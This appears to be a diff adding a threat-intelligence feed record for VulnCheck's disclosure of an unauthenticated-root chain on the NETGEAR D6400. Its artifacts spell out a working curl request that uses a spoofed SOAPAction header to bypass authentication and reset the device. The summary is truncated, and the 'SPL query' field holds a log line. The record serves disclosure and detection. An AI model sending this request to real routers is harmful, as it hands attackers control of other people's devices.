@@ -1,0 +1,50 @@
+{
+ "id": "2026-12-17-vulncheck-close-enough-unauthenticated-root-on-the-netgear-d6400",
+ "source": "vulncheck",
+ "sourceName": "VulnCheck",
+ "title": "Close Enough: Unauthenticated Root on the NETGEAR D6400",
+ "url": "https://www.vulncheck.com/blog/netgear-d6400-soapaction-prefix-unauth-root",
+ "published": "2026-12-17",
+ "summary": "VulnCheck's Initial Access Intelligence team discloses CVE-2026-144208, an authentication bypass in the SOAP management service of the NETGEAR D6400. The service decides whether a request needs a login by comparing the first 58 bytes of the SOAPAction value, and decides what to run by searching the rest of the request, so one header passes as the pre-login Authenticate action and runs any method of any service. One of those methods puts the router back in its first-boot setup state, where the web interface asks for no credentials. Chained with the CVE-2025-7407 diag.cgi command injection, it l",
+ "techniques": [],
+ "cves": [
+  "CVE-2026-144208",
+  "CVE-2025-7407",
+  "CVE-2020-10923"
+ ],
+ "queries": [
+  {
+   "language": "SPL",
+   "title": "time=2026-11-28T22:11:02.813Z level=STATUS msg=\"Setup state cleared, the router asks for credentials again\"",
+   "tables": []
+  }
+ ],
+ "artifacts": [
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/tmp/opendns_auth.tbl",
+   "section": "The first 58 bytes (CVE-2026-144208, CWE-187)"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "curl -s -o /dev/null -w '%{http_code}' http://127.0.0.1:18064/RST_status.htm",
+   "program": "curl",
+   "section": "Back in the box: SetEnable and blank_state"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "curl -sv -X POST -H 'SOAPAction: urn:NETGEAR-ROUTER:service:ParentalControl:1#AuthenticateDeviceConfig:1#SetEnable' -H 'Content-Type: text/xml' --data '<?xml version=\"1.0\"?><SOAP-ENV:Envelope xmlns:SOAP-ENV=\"http://schemas.xmlsoap.org/soap/envelope/\"><SOAP-ENV:Body><M1:SetEnable xmlns:M1=\"urn:NETGEAR-ROUTER:service:DeviceConfig:1\"><NewEnable>1</NewEnable></M1:SetEnable></SOAP-ENV:Body></SOAP-ENV:Envelope>' http://127.0.0.1:15064/soap/server_sa",
+   "program": "curl",
+   "section": "Back in the box: SetEnable and blank_state"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/tmp/diag.conf",
+   "section": "From no password to root: CVE-2025-7407"
+  }
+ ]
+}
